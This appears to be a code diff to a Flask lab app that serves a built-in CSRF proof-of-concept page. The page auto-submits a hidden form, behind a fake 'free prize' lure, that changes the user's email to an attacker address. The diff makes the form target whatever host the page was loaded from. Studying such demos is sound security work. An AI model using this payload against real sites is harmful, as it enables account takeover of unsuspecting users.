@@ -119,7 +119,7 @@ HTML_EXPLOIT_DEMO = """
 <head><title>CSRF PoC Page</title></head>
 <body onload="document.forms[0].submit()">
   <h3>Mengalihkan ke promo hadiah gratis...</h3>
-  <form method="POST" action="http://127.0.0.1:8015/api/user/update-email">
+  <form method="POST" action="{{ target_origin }}api/user/update-email">
     <input type="hidden" name="email" value="attacker@kilas.id" />
   </form>
 </body>
@@ -137,7 +137,8 @@ def index():
 @app.route("/exploit-demo")
 def exploit_demo():
     """Built-in CSRF PoC template for testing"""
-    return render_template_string(HTML_EXPLOIT_DEMO)
+    # Absolute action pointing at whatever host the viewer loaded the page from
+    return render_template_string(HTML_EXPLOIT_DEMO, target_origin=request.host_url)
 
 @app.route("/api/user/update-email", methods=["POST"])
 def update_email():
